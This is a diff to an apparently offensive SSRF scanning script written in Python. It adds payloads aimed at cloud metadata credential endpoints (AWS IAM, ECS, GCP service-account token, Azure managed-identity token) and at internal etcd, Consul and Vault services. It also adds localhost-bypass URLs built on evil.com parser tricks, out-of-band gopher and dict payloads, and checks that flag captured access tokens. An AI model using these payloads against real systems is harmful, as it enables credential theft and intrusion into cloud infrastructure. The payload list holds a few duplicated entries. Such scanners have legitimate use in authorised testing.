@@ -52,15 +52,23 @@ def finding(severity, title, url, payload, evidence=""):
 # ─────────────────────────────────────────────────────────
 
 METADATA_TARGETS = {
-    "AWS IMDSv1":          "http://169.254.169.254/latest/meta-data/",
+    # Cloud metadata / credential services (high signal first).
     "AWS IMDSv1 creds":    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "AWS IMDSv1":          "http://169.254.169.254/latest/meta-data/",
     "AWS IMDSv2 token":    "http://169.254.169.254/latest/api/token",
+    "ECS task metadata":   "http://169.254.170.2/v2/credentials",
     "GCP metadata":        "http://metadata.google.internal/computeMetadata/v1/",
+    "GCP SA token":        "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
     "Azure IMDS":          "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+    "Azure managed identity": "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fmanagement.azure.com%2F",
     "DigitalOcean":        "http://169.254.169.254/metadata/v1/",
     "Oracle Cloud":        "http://169.254.169.254/opc/v1/instance/",
     "Alibaba Cloud":       "http://100.100.100.200/latest/meta-data/",
     "Kubernetes API":      "https://kubernetes.default.svc/api/",
+    # Internal control planes / credential stores.
+    "etcd":                "http://127.0.0.1:2379/version",
+    "Consul":              "http://127.0.0.1:8500/v1/agent/self",
+    "Vault":               "http://127.0.0.1:8200/v1/sys/health",
     "Docker socket":       "http://localhost:2375/containers/json",
     "Localhost admin":     "http://127.0.0.1:8080/admin",
     "Localhost admin 2":   "http://localhost/admin",
@@ -80,6 +88,21 @@ LOCALHOST_BYPASSES = [
     "http://①②⑦.⓪.⓪.①",    # unicode
     "http://localhost.evil.com@127.0.0.1",
     "http://evil.com#@127.0.0.1",
+    # Parser/confusion variants and DNS names that resolve to loopback.
+    "http://127.0.0.1.nip.io",
+    "http://127.0.0.1.sslip.io",
+    "http://localtest.me",
+    "http://127.1.1.1",
+    "http://0",
+    "http://0.0.0.0",
+    "http://[::ffff:127.0.0.1]",
+    "http://[0:0:0:0:0:ffff:127.0.0.1]",
+    "http://127.0.0.1@evil.com",
+    "http://evil.com@127.0.0.1",
+    "http://127.0.0.1%2f@evil.com",
+    "http://127.0.0.1?@evil.com",
+    "http://127.0.0.1#@evil.com",
+    "http://127.0.0.1%00.evil.com",
 ]
 
 # Common URL parameters used for SSRF
@@ -204,6 +227,17 @@ def test_ssrf_param(base_url: str, param: str, payload: str, session: requests.S
                         test_url, payload,
                         f"Indicator '{ind}' found: {r.text[:300]}")
                 return True
+        # GCP/Azure token endpoints return a bearer token object.
+        if '"access_token"' in body and '"expires_in"' in body:
+            finding("CRITICAL", f"SSRF -> Cloud token endpoint via {param}",
+                    test_url, payload, r.text[:300])
+            return True
+        for marker in ('"azEnvironment"', '"vmId"', '"initialized"',
+                       '"buildDate"', '"etcdserver"'):
+            if marker.lower() in body:
+                finding("HIGH", f"SSRF -> Internal control-plane response via {param}",
+                        test_url, payload, r.text[:300])
+                return True
 
         # Local-service indicator: require a *distinctive* marker,
         # not generic SPA text. Strong signals only.
@@ -237,7 +271,7 @@ def probe_metadata_endpoints(base_url: str, params: List[str], session: requests
     """Probe all cloud metadata endpoints via identified SSRF params."""
     print(f"\033[1;35m[*] SSRF metadata probe on {base_url}\033[0m")
     for name, meta_url in METADATA_TARGETS.items():
-        for param in params[:4]:
+        for param in params[:3]:
             if _budget_exhausted():
                 print("   [~] request/time budget reached — stopping metadata probe")
                 return
@@ -264,7 +298,7 @@ def probe_localhost_bypass(base_url: str, params: List[str], session: requests.S
         "redis_version", "memcached",
     ]
     for bypass in LOCALHOST_BYPASSES:
-        for param in params[:3]:
+        for param in params[:2]:
             if _budget_exhausted():
                 return
             test_url = f"{base_url}?{param}={quote(bypass + '/admin')}"
@@ -415,6 +449,12 @@ def generate_oob_payloads(oob_domain: str) -> List[str]:
         f"http://{oob_domain}@127.0.0.1/",
         f"http://127.0.0.1@{oob_domain}/",
         f"http://[::ffff:127.0.0.1]@{oob_domain}/",
+        f"http://{oob_domain}@127.0.0.1/",
+        f"http://127.0.0.1@{oob_domain}/",
+        f"http://{oob_domain}#@127.0.0.1/",
+        f"http://127.0.0.1#{oob_domain}/",
+        f"http://{oob_domain}%00@127.0.0.1/",
+        f"http://{oob_domain}?next=http://169.254.169.254/",
         f"gopher://{oob_domain}/_",
         f"dict://{oob_domain}:11211/",
         # IP/parser variants for localhost and metadata services.
